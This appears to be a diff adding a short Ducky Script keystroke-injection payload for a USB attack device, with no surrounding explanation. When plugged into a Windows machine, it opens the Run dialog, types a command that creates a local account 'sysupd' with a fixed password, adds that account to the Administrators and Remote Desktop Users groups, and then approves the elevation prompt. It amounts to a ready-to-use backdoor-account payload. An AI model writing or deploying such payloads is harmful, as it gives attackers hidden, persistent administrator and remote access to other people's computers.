@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING cmd /c net user sysupd P@ssw0rd123 /add & net localgroup administrators sysupd /add & net
+STRING  localgroup "Remote Desktop Users" sysupd /add
+ENTER
+DELAY 2500
+ALT y
